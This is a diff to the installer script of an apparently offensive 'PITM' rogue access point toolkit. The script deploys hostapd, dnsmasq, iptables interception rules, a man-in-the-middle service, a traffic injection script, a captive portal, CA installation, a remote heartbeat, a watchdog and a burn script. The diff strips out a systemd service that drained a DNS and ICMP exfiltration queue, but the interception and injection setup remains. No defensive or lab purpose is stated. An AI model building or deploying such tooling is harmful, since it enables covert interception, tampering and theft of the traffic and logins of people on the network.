@@ -93,9 +93,6 @@ WORKER_URL=$WORKER_URL
 CF_API_KEY=$CF_API_KEY
 TAILSCALE_AUTHKEY=$TAILSCALE_AUTHKEY
 PORTAL_TEMPLATE=$PORTAL_TEMPLATE
-EXFIL_DNS=${EXFIL_DNS:-}
-EXFIL_ICMP=${EXFIL_ICMP:-}
-EXFIL_INTERVAL=${EXFIL_INTERVAL:-15}
 EOF
 mv -f "$CONF_DIR/config.env.tmp" "$CONF_DIR/config.env"
 chmod 600 "$CONF_DIR/config.env"
@@ -154,7 +151,6 @@ pip3 install --break-system-packages beautifulsoup4 lxml 2>/dev/null || true
 cp -a "$SCRIPT_DIR/inject.py"        "$INSTALL_DIR/inject.py"
 cp -a "$SCRIPT_DIR/portal.py"        "$INSTALL_DIR/portal.py"
 cp -a "$SCRIPT_DIR/heartbeat.py"     "$INSTALL_DIR/heartbeat.py"
-cp -a "$SCRIPT_DIR/exfil.py"         "$INSTALL_DIR/exfil.py" 2>/dev/null || true
 cp -a "$SCRIPT_DIR/iptables-pitm.sh" "$INSTALL_DIR/iptables-pitm.sh"
 cp -a "$SCRIPT_DIR/ensure-ca.sh"     "$INSTALL_DIR/ensure-ca.sh" 2>/dev/null || true
 cp -a "$SCRIPT_DIR/watchdog.sh"      "$INSTALL_DIR/watchdog.sh" 2>/dev/null || true
@@ -405,26 +401,6 @@ StandardError=append:/var/log/pitm/heartbeat.log
 WantedBy=multi-user.target
 EOF
 
-# multi-channel exfil drain
-cat > /etc/systemd/system/pitm-exfil.service <<EOF
-[Unit]
-Description=PITM multi-channel exfil queue drain
-After=network-online.target pitm-mitm.service
-Wants=network-online.target
-
-[Service]
-Type=simple
-EnvironmentFile=$CONF_DIR/config.env
-ExecStart=/usr/bin/python3 $INSTALL_DIR/exfil.py
-Restart=always
-RestartSec=5
-StartLimitIntervalSec=0
-StandardOutput=append:/var/log/pitm/exfil.log
-StandardError=append:/var/log/pitm/exfil.log
-
-[Install]
-WantedBy=multi-user.target
-EOF
 
 # Hardened watchdog (service + timer)
 cat > "$INSTALL_DIR/watchdog.sh" <<'WATCHDOG'
@@ -435,7 +411,7 @@ set -euo pipefail
 # shellcheck disable=SC1091
 source /etc/pitm/config.env 2>/dev/null || true
 
-SERVICES=(pitm-ap-network hostapd dnsmasq nginx pitm-iptables pitm-mitm pitm-portal-api pitm-heartbeat pitm-exfil)
+SERVICES=(pitm-ap-network hostapd dnsmasq nginx pitm-iptables pitm-mitm pitm-portal-api pitm-heartbeat)
 LOG=/var/log/pitm/watchdog.log
 mkdir -p /var/log/pitm
 
@@ -560,7 +536,6 @@ systemctl enable \
   pitm-portal-api \
   pitm-mitm \
   pitm-heartbeat \
-  pitm-exfil \
   pitm-watchdog.timer \
   netfilter-persistent 2>/dev/null || true
 
@@ -574,7 +549,7 @@ netfilter-persistent save 2>/dev/null || true
 systemctl restart dnsmasq nginx pitm-portal-api
 systemctl restart hostapd
 sleep 1
-systemctl restart pitm-mitm pitm-heartbeat pitm-exfil
+systemctl restart pitm-mitm pitm-heartbeat
 systemctl enable --now pitm-watchdog.timer
 
 # Refresh CA into portal after mitm has had a chance to write its own
@@ -597,7 +572,7 @@ chmod +x /opt/pitm/burn.sh /opt/pitm/watchdog.sh 2>/dev/null || true
 info "=========================================="
 info "Deploy complete — post-boot health check"
 FAILED=0
-for s in pitm-ap-network hostapd dnsmasq nginx pitm-iptables pitm-mitm pitm-portal-api pitm-heartbeat pitm-exfil; do
+for s in pitm-ap-network hostapd dnsmasq nginx pitm-iptables pitm-mitm pitm-portal-api pitm-heartbeat; do
   if systemctl is-active --quiet "$s"; then
     info "  $s : active"
   else
